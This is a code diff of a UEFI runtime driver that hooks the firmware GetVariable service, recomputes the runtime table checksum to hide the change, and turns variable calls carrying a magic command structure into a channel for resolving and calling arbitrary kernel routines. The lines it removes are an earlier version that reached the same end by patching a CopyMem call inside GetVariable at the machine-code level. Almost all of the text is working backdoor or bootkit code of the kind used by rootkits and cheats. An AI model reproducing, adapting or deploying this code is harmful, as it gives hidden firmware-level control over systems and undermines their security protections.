@@ -3,7 +3,6 @@
 #include <Library/UefiRuntimeServicesTableLib.h>
 #include <Library/UefiDriverEntryPoint.h>
 #include <Library/BaseLib.h>
-#include <Library/BaseMemoryLib.h>
 #include <Guid/EventGroup.h>
 
 #define CMD_MAGIC   0x12345678
@@ -11,7 +10,6 @@
 
 typedef UINT64 (EFIAPI *GENERIC_FN)();
 typedef VOID * (EFIAPI *MM_GET_SYSTEM_ROUTINE_ADDRESS)(IN VOID *Name);
-typedef VOID   (EFIAPI *COPY_MEM_FN)(OUT VOID *Dest, IN VOID *Src, IN UINTN Length);
 
 typedef struct {
     UINT32   Magic;
@@ -22,9 +20,9 @@ typedef struct {
     UINT32   Status;
 } CALL_COMMAND;
 
-static COPY_MEM_FN                   gOrigCopyMem;
-static MM_GET_SYSTEM_ROUTINE_ADDRESS gMmGetSystemRoutineAddress;
+static EFI_GET_VARIABLE              gOrigGetVariable;
 static EFI_EVENT                     gVamEvent;
+static MM_GET_SYSTEM_ROUTINE_ADDRESS gMmGetSystemRoutineAddress;
 
 static UINT64
 DispatchCall (GENERIC_FN Fn, UINT32 Count, UINT64 *A)
@@ -43,18 +41,21 @@ DispatchCall (GENERIC_FN Fn, UINT32 Count, UINT64 *A)
     }
 }
 
-static VOID EFIAPI
-HookedCopyMem (
-    OUT VOID   *Dest,
-    IN  VOID   *Src,
-    IN  UINTN   Length
+static EFI_STATUS EFIAPI
+HookedGetVariable (
+    IN     CHAR16    *VariableName,
+    IN     EFI_GUID  *VendorGuid,
+    OUT    UINT32    *Attributes    OPTIONAL,
+    IN OUT UINTN     *DataSize,
+    OUT    VOID      *Data          OPTIONAL
     )
 {
     DisableInterrupts();
 
-    if (Dest != NULL && Length >= sizeof(CALL_COMMAND))
+    if (VariableName != NULL && Data != NULL &&
+        *DataSize >= sizeof(CALL_COMMAND))
     {
-        CALL_COMMAND *Cmd = (CALL_COMMAND *)Dest;
+        CALL_COMMAND *Cmd = (CALL_COMMAND *)Data;
 
         if (Cmd->Magic == CMD_MAGIC && Cmd->Status == 0)
         {
@@ -66,11 +67,11 @@ HookedCopyMem (
                         (MM_GET_SYSTEM_ROUTINE_ADDRESS)Cmd->Args[0];
                     Cmd->Status = 1;
                     EnableInterrupts();
-                    return;
+                    return EFI_SUCCESS;
                 }
                 Cmd->Status = 2;
                 EnableInterrupts();
-                return;
+                return EFI_SUCCESS;
             }
 
             VOID *Addr = gMmGetSystemRoutineAddress(Cmd->FunctionName);
@@ -78,7 +79,7 @@ HookedCopyMem (
             {
                 Cmd->Status = 2;
                 EnableInterrupts();
-                return;
+                return EFI_SUCCESS;
             }
 
             if (Cmd->ArgCount > MAX_ARGS)
@@ -90,12 +91,13 @@ HookedCopyMem (
                                    Cmd->Args);
             Cmd->Status = 1;
             EnableInterrupts();
-            return;
+            return EFI_SUCCESS;
         }
     }
 
-    gOrigCopyMem(Dest, Src, Length);
+    EFI_STATUS Status = gOrigGetVariable(VariableName, VendorGuid, Attributes, DataSize, Data);
     EnableInterrupts();
+    return Status;
 }
 
 static VOID EFIAPI
@@ -104,51 +106,9 @@ VirtualAddressMapChangeEvent (
     IN VOID       *Context
     )
 {
-    gRT->ConvertPointer(0, (VOID **)&gOrigCopyMem);
+    gRT->ConvertPointer(0, (VOID **)&gOrigGetVariable);
     gRT->ConvertPointer(0, (VOID **)&gMmGetSystemRoutineAddress);
 }
-
-}
-
-
-
-static BOOLEAN
-PatchCopyMemCall (VOID)
-{
-    UINT8 *Scan = (UINT8 *)gRT->GetVariable;
-
-    for (UINTN i = 0; i < 0x300; ) {
-        UINTN Len = LdeGetLength(&Scan[i]);
-        if (Len == 0) {
-            break;
-        }
-
-        if (Len == 5 && Scan[i] == 0xE8) {
-            INT32 Rel = *(INT32 *)&Scan[i + 1];
-            UINT8 *Target = &Scan[i + 5] + Rel;
-
-            for (UINTN j = 0; j < 0x40; j++) {
-                if (Target[j] == 0xF3 &&
-                   (Target[j+1] == 0xA4 ||
-                   (Target[j+1] == 0x48 && Target[j+2] == 0xA5)))
-                {
-                    gOrigCopyMem = (COPY_MEM_FN)Target;
-
-                    INT32 NewRel = (INT32)((UINT8 *)HookedCopyMem - &Scan[i + 5]);
-                    *(INT32 *)&Scan[i + 1] = NewRel;
-
-                    return TRUE;
-                }
-            }
-        }
-
-        i += Len;
-    }
-
-    return FALSE;
-}
-
-
 
 EFI_STATUS EFIAPI
 RuntimeDriverEntry (
@@ -156,9 +116,11 @@ RuntimeDriverEntry (
     IN EFI_SYSTEM_TABLE  *SystemTable
     )
 {
-    if (!PatchCopyMemCall()) {
-        return EFI_NOT_FOUND;
-    }
+    gOrigGetVariable = gRT->GetVariable;
+    gRT->GetVariable = HookedGetVariable;
+
+    gRT->Hdr.CRC32 = 0;
+    gBS->CalculateCrc32((UINT8 *)gRT, gRT->Hdr.HeaderSize, &gRT->Hdr.CRC32);
 
     gBS->CreateEventEx(
         EVT_NOTIFY_SIGNAL,
